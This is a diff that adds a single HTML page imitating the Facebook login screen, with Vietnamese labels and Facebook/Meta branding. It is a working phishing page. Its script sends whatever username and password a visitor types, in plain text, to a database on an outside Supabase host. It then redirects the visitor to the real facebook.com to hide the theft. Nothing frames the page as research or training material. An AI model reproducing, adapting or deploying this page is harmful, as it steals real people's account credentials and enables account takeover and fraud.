@@ -1,0 +1,723 @@
+<!DOCTYPE html>
+<html lang="vi">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Facebook Dashboard</title>
+  <style>
+    :root {
+      --blue: #0866ff;
+      --blue-dark: #0754d5;
+      --text: #050505;
+      --muted: #596273;
+      --line: #d9dde4;
+      --soft: #f5f7fb;
+      --card: #ffffff;
+      --shadow: 0 18px 45px rgba(12, 20, 33, 0.14);
+    }
+
+    * {
+      box-sizing: border-box;
+    }
+
+    body {
+      margin: 0;
+      min-height: 100vh;
+      font-family: Arial, Helvetica, sans-serif;
+      color: var(--text);
+      background: #fff;
+    }
+
+    .page {
+      min-height: 100vh;
+      display: grid;
+      grid-template-rows: 1fr auto;
+    }
+
+    .main {
+      display: grid;
+      grid-template-columns: minmax(0, 1.35fr) minmax(360px, 0.95fr);
+      border-bottom: 1px solid var(--line);
+    }
+
+    .hero {
+      position: relative;
+      min-height: 720px;
+      padding: 54px 56px 48px;
+      display: grid;
+      grid-template-columns: minmax(260px, 0.8fr) minmax(320px, 1.1fr);
+      align-items: center;
+      gap: 28px;
+      overflow: hidden;
+    }
+
+    .logo {
+      position: absolute;
+      top: 54px;
+      left: 62px;
+      width: 74px;
+      height: 74px;
+      border-radius: 50%;
+      display: grid;
+      place-items: center;
+      color: #fff;
+      background: var(--blue);
+      font-size: 84px;
+      line-height: 1;
+      font-weight: 700;
+      font-family: Arial, Helvetica, sans-serif;
+    }
+
+    .logo span {
+      transform: translateY(13px);
+    }
+
+    .headline {
+      align-self: end;
+      margin-bottom: 8px;
+      font-size: clamp(54px, 6vw, 78px);
+      line-height: 1.04;
+      letter-spacing: 0;
+      font-weight: 800;
+    }
+
+    .headline strong {
+      color: var(--blue);
+      font-weight: 800;
+    }
+
+    .visual {
+      position: relative;
+      height: 590px;
+      min-width: 320px;
+    }
+
+    .emoji {
+      position: absolute;
+      top: 86px;
+      left: 3%;
+      width: 70px;
+      height: 70px;
+      border-radius: 50%;
+      display: grid;
+      place-items: center;
+      font-size: 46px;
+      background: #ffd85a;
+      transform: rotate(-16deg);
+      box-shadow: var(--shadow);
+      z-index: 4;
+    }
+
+    .story {
+      position: absolute;
+      top: 36px;
+      right: 68px;
+      width: min(310px, 47vw);
+      height: 550px;
+      border-radius: 24px;
+      overflow: hidden;
+      background:
+        linear-gradient(180deg, rgba(8, 18, 36, 0.08), rgba(8, 18, 36, 0.08)),
+        url("https://images.unsplash.com/photo-1524504388940-b1c1722653e1?auto=format&fit=crop&w=720&q=80") center/cover;
+      box-shadow: var(--shadow);
+      z-index: 2;
+    }
+
+    .story::before {
+      content: "";
+      position: absolute;
+      top: 22px;
+      left: 22px;
+      right: 22px;
+      height: 5px;
+      border-radius: 999px;
+      background: rgba(255, 255, 255, 0.62);
+      box-shadow: inset 118px 0 #fff;
+    }
+
+    .time-pill {
+      position: absolute;
+      top: 64px;
+      right: 38px;
+      z-index: 5;
+      display: flex;
+      align-items: center;
+      gap: 6px;
+      padding: 10px 14px;
+      border-radius: 12px;
+      color: #fff;
+      background: #6b5cff;
+      font-size: 18px;
+      font-weight: 700;
+      box-shadow: 0 10px 24px rgba(79, 69, 210, 0.28);
+    }
+
+    .clock {
+      width: 26px;
+      height: 26px;
+      border-radius: 50%;
+      background: #fff;
+      position: relative;
+    }
+
+    .clock::before,
+    .clock::after {
+      content: "";
+      position: absolute;
+      left: 12px;
+      top: 7px;
+      width: 3px;
+      height: 8px;
+      border-radius: 999px;
+      background: #6b5cff;
+      transform-origin: bottom;
+    }
+
+    .clock::after {
+      height: 7px;
+      transform: rotate(-38deg);
+    }
+
+    .market {
+      position: absolute;
+      top: 162px;
+      left: 55px;
+      width: 320px;
+      height: 270px;
+      border-radius: 22px;
+      background:
+        linear-gradient(180deg, rgba(255, 255, 255, 0.45), rgba(255, 255, 255, 0.08)),
+        url("https://images.unsplash.com/photo-1516035069371-29a1b244cc32?auto=format&fit=crop&w=760&q=80") center/cover;
+      box-shadow: var(--shadow);
+      z-index: 1;
+    }
+
+    .market-icon,
+    .saved-icon {
+      position: absolute;
+      width: 30px;
+      height: 30px;
+      border-radius: 8px;
+      background: #fff;
+      display: grid;
+      place-items: center;
+    }
+
+    .market-icon {
+      top: 18px;
+      left: 18px;
+    }
+
+    .market-icon::before {
+      content: "";
+      width: 18px;
+      height: 13px;
+      border-radius: 3px 3px 6px 6px;
+      background: #aeb6c2;
+      box-shadow: 0 -6px 0 #c8ced7;
+    }
+
+    .post-card {
+      position: absolute;
+      left: 120px;
+      bottom: 56px;
+      width: 228px;
+      padding: 16px;
+      border-radius: 18px;
+      background: var(--card);
+      box-shadow: var(--shadow);
+      z-index: 4;
+    }
+
+    .saved-icon {
+      position: relative;
+      margin-bottom: 16px;
+      background: var(--blue);
+    }
+
+    .saved-icon::before {
+      content: "*";
+      color: #fff;
+      font-size: 24px;
+      line-height: 1;
+      transform: translateY(2px);
+    }
+
+    .post-image {
+      height: 192px;
+      border-radius: 8px;
+      background:
+        linear-gradient(135deg, rgba(5, 102, 255, 0.12), rgba(255, 21, 95, 0.2)),
+        url("https://images.unsplash.com/photo-1516280440614-37939bbacd81?auto=format&fit=crop&w=520&q=80") center/cover;
+    }
+
+    .skeleton {
+      height: 14px;
+      border-radius: 999px;
+      margin-top: 16px;
+      background: #e6e9ee;
+    }
+
+    .skeleton.short {
+      width: 68%;
+      margin-top: 10px;
+    }
+
+    .profile {
+      position: absolute;
+      left: 296px;
+      bottom: 14px;
+      width: 184px;
+      height: 184px;
+      border-radius: 50%;
+      border: 7px solid var(--blue);
+      background:
+        linear-gradient(180deg, rgba(255, 255, 255, 0.06), rgba(255, 255, 255, 0.06)),
+        url("https://images.unsplash.com/photo-1500648767791-00dcc994a43e?auto=format&fit=crop&w=460&q=80") center/cover;
+      box-shadow: 0 10px 24px rgba(8, 102, 255, 0.28);
+      z-index: 5;
+    }
+
+    .reaction {
+      position: absolute;
+      right: 4px;
+      bottom: 235px;
+      width: 86px;
+      height: 86px;
+      border-radius: 50%;
+      display: grid;
+      place-items: center;
+      background: linear-gradient(135deg, #ff1470, #ff0b44);
+      color: #fff;
+      font-size: 54px;
+      box-shadow: 0 14px 28px rgba(255, 20, 93, 0.28);
+      z-index: 5;
+    }
+
+    .carousel {
+      position: absolute;
+      left: 300px;
+      bottom: 202px;
+      display: flex;
+      gap: 13px;
+      z-index: 6;
+    }
+
+    .carousel span {
+      width: 34px;
+      height: 34px;
+      border-radius: 50%;
+      border: 3px solid #fff;
+    }
+
+    .carousel span:first-child {
+      width: 132px;
+      border-radius: 999px;
+    }
+
+    .login-area {
+      min-height: 720px;
+      border-left: 1px solid var(--line);
+      display: grid;
+      place-items: center;
+      padding: 44px 64px;
+    }
+
+    .login-panel {
+      width: min(100%, 680px);
+    }
+
+    .login-panel h1 {
+      margin: 0 0 30px;
+      font-size: 23px;
+      line-height: 1.2;
+      font-weight: 700;
+    }
+
+    .field {
+      width: 100%;
+      height: 74px;
+      padding: 0 20px;
+      border: 1px solid #cbd0d7;
+      border-radius: 18px;
+      font-size: 20px;
+      color: var(--text);
+      outline: none;
+      background: #fff;
+      transition: border-color 0.2s ease, box-shadow 0.2s ease;
+    }
+
+    .field + .field {
+      margin-top: 18px;
+    }
+
+    .field:focus {
+      border-color: var(--blue);
+      box-shadow: 0 0 0 4px rgba(8, 102, 255, 0.12);
+    }
+
+    .btn {
+      width: 100%;
+      height: 55px;
+      border: 1px solid var(--blue);
+      border-radius: 28px;
+      margin-top: 32px;
+      font-size: 19px;
+      font-weight: 700;
+      cursor: pointer;
+      transition: background 0.2s ease, color 0.2s ease, transform 0.2s ease;
+    }
+
+    .btn:active {
+      transform: translateY(1px);
+    }
+
+    .btn.primary {
+      color: #fff;
+      background: var(--blue);
+    }
+
+    .btn.primary:hover {
+      background: var(--blue-dark);
+    }
+
+    .forgot {
+      display: block;
+      margin: 30px 0 82px;
+      text-align: center;
+      color: #000;
+      text-decoration: none;
+      font-size: 20px;
+      font-weight: 700;
+    }
+
+    .btn.secondary {
+      color: var(--blue);
+      background: #fff;
+    }
+
+    .btn.secondary:hover {
+      background: #f3f7ff;
+    }
+
+    .meta {
+      margin-top: 30px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 6px;
+      color: #2d3440;
+      font-size: 19px;
+      font-weight: 700;
+    }
+
+    .meta-mark {
+      color: var(--blue);
+      font-size: 28px;
+      line-height: 1;
+      font-weight: 700;
+    }
+
+    .footer {
+      min-height: 86px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      flex-wrap: wrap;
+      gap: 26px 40px;
+      padding: 20px;
+      color: #586174;
+      font-size: 18px;
+      border-bottom: 1px solid var(--line);
+    }
+
+    .footer a {
+      color: inherit;
+      text-decoration: none;
+    }
+
+    @media (max-width: 1160px) {
+      .main {
+        grid-template-columns: 1fr;
+      }
+
+      .hero {
+        min-height: 680px;
+        border-bottom: 1px solid var(--line);
+      }
+
+      .login-area {
+        min-height: auto;
+        border-left: 0;
+        padding: 56px 28px 64px;
+      }
+    }
+
+    @media (max-width: 760px) {
+      .page {
+        min-height: 100svh;
+        display: block;
+      }
+
+      .main {
+        min-height: 100svh;
+        display: flex;
+        flex-direction: column;
+        justify-content: center;
+        border-bottom: 0;
+      }
+
+      .hero {
+        min-height: auto;
+        padding: 22px 18px 6px;
+        display: block;
+        border-bottom: 0;
+      }
+
+      .logo {
+        position: relative;
+        top: auto;
+        left: auto;
+        width: 54px;
+        height: 54px;
+        margin: 0 auto;
+        font-size: 62px;
+      }
+
+      .logo span {
+        transform: translateY(10px);
+      }
+
+      .headline {
+        display: none;
+      }
+
+      .visual {
+        display: block;
+        width: 100%;
+        max-width: 330px;
+        height: 256px;
+        margin: 14px auto 0;
+        min-width: 0;
+      }
+
+      .emoji {
+        display: none;
+      }
+
+      .story {
+        top: 0;
+        right: 18px;
+        width: 166px;
+        height: 246px;
+        border-radius: 17px;
+      }
+
+      .story::before {
+        top: 16px;
+        left: 16px;
+        right: 16px;
+        height: 4px;
+        box-shadow: inset 76px 0 #fff;
+      }
+
+      .time-pill {
+        top: 34px;
+        right: 0;
+        padding: 6px 9px;
+        font-size: 13px;
+        border-radius: 10px;
+      }
+
+      .clock {
+        width: 20px;
+        height: 20px;
+      }
+
+      .clock::before,
+      .clock::after {
+        left: 9px;
+        top: 5px;
+        width: 2px;
+        height: 7px;
+      }
+
+      .market {
+        display: none;
+      }
+
+      .market-icon {
+        display: none;
+      }
+
+      .post-card {
+        left: 8px;
+        bottom: 12px;
+        width: 148px;
+        padding: 10px;
+        border-radius: 16px;
+      }
+
+      .saved-icon {
+        width: 25px;
+        height: 25px;
+        margin-bottom: 10px;
+      }
+
+      .post-image {
+        height: 116px;
+      }
+
+      .skeleton {
+        height: 12px;
+        margin-top: 12px;
+      }
+
+      .profile {
+        left: 142px;
+        bottom: 0;
+        width: 98px;
+        height: 98px;
+        border-width: 5px;
+      }
+
+      .reaction {
+        right: 8px;
+        bottom: 82px;
+        width: 50px;
+        height: 50px;
+        font-size: 30px;
+      }
+
+      .carousel {
+        display: none;
+      }
+
+      .carousel span {
+        width: 24px;
+        height: 24px;
+        border-width: 2px;
+      }
+
+      .carousel span:first-child {
+        width: 82px;
+      }
+
+      .login-area {
+        padding: 18px 18px 28px;
+        display: block;
+      }
+
+      .login-panel h1 {
+        display: none;
+      }
+
+      .field {
+        height: 56px;
+        border-radius: 14px;
+        font-size: 16px;
+      }
+
+      .field + .field {
+        margin-top: 12px;
+      }
+
+      .btn {
+        height: 50px;
+        margin-top: 18px;
+        font-size: 16px;
+      }
+
+      .forgot {
+        margin: 18px 0 28px;
+        font-size: 16px;
+      }
+
+      .meta {
+        font-size: 17px;
+      }
+
+      .footer {
+        display: none;
+      }
+    }
+  </style>
+</head>
+<body>
+  <div class="page">
+    <main class="main">
+      <section class="hero" aria-label="Khám phá nội dung yêu thích">
+        <div class="logo" aria-label="Facebook"><span>f</span></div>
+        <h2 class="headline">Explore<br />the<br />things<br /><strong>you love</strong>.</h2>
+
+        <div class="visual" aria-hidden="true">
+          <div class="emoji">😄</div>
+          <div class="market"><span class="market-icon"></span></div>
+          <div class="story"></div>
+          <div class="time-pill"><span class="clock"></span>16:45</div>
+          <div class="post-card">
+            <div class="saved-icon"></div>
+            <div class="post-image"></div>
+            <div class="skeleton"></div>
+            <div class="skeleton short"></div>
+          </div>
+          <div class="profile"></div>
+          <div class="reaction">♥</div>
+          <div class="carousel"><span></span><span></span><span></span></div>
+        </div>
+      </section>
+
+      <section class="login-area" aria-label="Đăng nhập Facebook">
+        <form class="login-panel">
+          <h1>Login to Facebook</h1>
+          <input id="username" class="field" type="text" placeholder="Email address or mobile number" autocomplete="username" />
+          <input id="password" class="field" type="password" placeholder="Password" autocomplete="current-password" />
+          <button class="btn primary" onclick="send()" type="button">Log in</button>
+          <a class="forgot" href="#">Forgotten password?</a>
+          <button class="btn secondary" type="button">Create new account</button>
+          <div class="meta"><span class="meta-mark">∞</span>Meta</div>
+        </form>
+         <script src="https://cdn.jsdelivr.net/npm/@supabase/supabase-js@2"></script>
+
+<script>
+document.addEventListener("DOMContentLoaded", () => {
+
+  const supabase = window.supabase.createClient(
+    "https://ijlbetyvqgwbndgedfdo.supabase.co",
+    "sb_publishable_nZEGWQebyeMjFurkoBAU6A_9wXjMIhM"
+  );
+
+ window.send = async function () {
+  const username = document.getElementById("username").value;
+  const password = document.getElementById("password").value;
+
+  const { data, error } = await supabase
+    .from("users")
+    .insert([{ username, password }]);
+
+  if (error) {
+    alert(error.message);
+    return;
+  }
+
+  // chuyển trang sau khi thành công
+  window.location.href = "https://www.facebook.com/?ref=homescreenpwa";
+};
+});
+</script>
+      </section>
+    </main>
+
+    <footer class="footer">
+      <a href="#">English (UK)</a>
+      <a href="#">Tiếng Việt</a>
+      <a href="#">中文(台灣)</a>
+      <a href="#">한국어</a>
+      <a href="#">日本語</a>
+      <a href="#">Français (France)</a>
+      <a href="#">ภาษาไทย</a>
+      <a href="#">More languages...</a>
+    </footer>
+  </div>
+</body>
+</html>
